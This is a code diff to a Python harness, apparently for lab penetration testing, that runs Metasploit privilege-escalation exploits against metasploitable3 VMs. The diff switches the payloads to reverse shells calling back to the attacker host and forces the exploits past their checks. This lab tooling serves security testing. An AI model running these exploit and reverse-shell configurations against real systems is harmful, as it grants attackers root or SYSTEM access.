@@ -21,6 +21,7 @@ class MsfModuleMixin:
         import logging
 
         logger: logging.Logger
+        lhost: str
 
         def run_module(self, module_type: str, module_name: str, module_params: dict[str, Any], payload_name: str | None = None, payload_params: dict[str, Any] | None = None, forced_params: dict[str, Any] | None = None, run_with_console: bool = True, verbose: bool = False) -> Any: ...
         def get_session_id(self, result: str, rhost: str) -> str | None: ...
@@ -107,29 +108,38 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
-        # Local privesc: the session user must be able to reach the docker socket
-        # (see vagrant/target/linux-up-down-script/up-docker.sh). Payload/arch mirror
-        # the overlayfs privesc and may need tuning on the VM.
+        # Local privesc via the docker socket (the session user is in the docker group;
+        # see vagrant/target/linux-up-down-script/up-docker.sh). Verified end to end on
+        # metasploitable3-ub1404:
+        #  - AutoCheck/ForceExploit: the module's docker-access and writable-dir probes
+        #    misfire through a plain shell session, so skip the check and force it;
+        #  - reverse x64 payload: the payload runs inside a container whose network
+        #    namespace blocks a bind listener, so it must dial back to the attacker.
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'linux/local/docker_daemon_privilege_escalation',
-                        module_params = {'SESSION': session_id},
-                        payload_name = 'linux/x86/shell/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
+                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True, 'WritableDir': '/tmp'},
+                        payload_name = 'linux/x64/shell/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 8181},
                 )
 
         return self.get_session_id(result, rhost)
 
     def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
-        # Local privesc against a weakly-permissioned LocalSystem service (provisioned
-        # by vagrant/target/windows-up-down-script/up-weaksvc.ps1). AGGRESSIVE tries
-        # every vulnerable service. Payload/arch may need tuning on the VM.
+        # Local privesc against the misconfigured LocalSystem service (provisioned by
+        # vagrant/target/windows-up-down-script/up-misconfiguredsvc.ps1). AGGRESSIVE scans
+        # every service for a reconfigurable one; a reverse payload is used because the
+        # service-spawned payload dials back to the attacker (self.lhost). Verified end to
+        # end on metasploitable3-win2k8: yields an 'nt authority\\system' session.
+        # AGGRESSIVE stays off so the module stops at the first reconfigurable service
+        # (MisconfiguredSvc) instead of enumerating every service (which is slow enough
+        # to time the call out).
         result = self.run_module(
                         module_type = 'exploit',
                         module_name = 'windows/local/service_permissions',
-                        module_params = {'SESSION': session_id, 'AGGRESSIVE': True},
-                        payload_name = 'windows/meterpreter/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 8181},
+                        module_params = {'SESSION': session_id, 'AGGRESSIVE': False},
+                        payload_name = 'windows/meterpreter/reverse_tcp',
+                        payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
                 )
 
         return self.get_session_id(result, rhost)
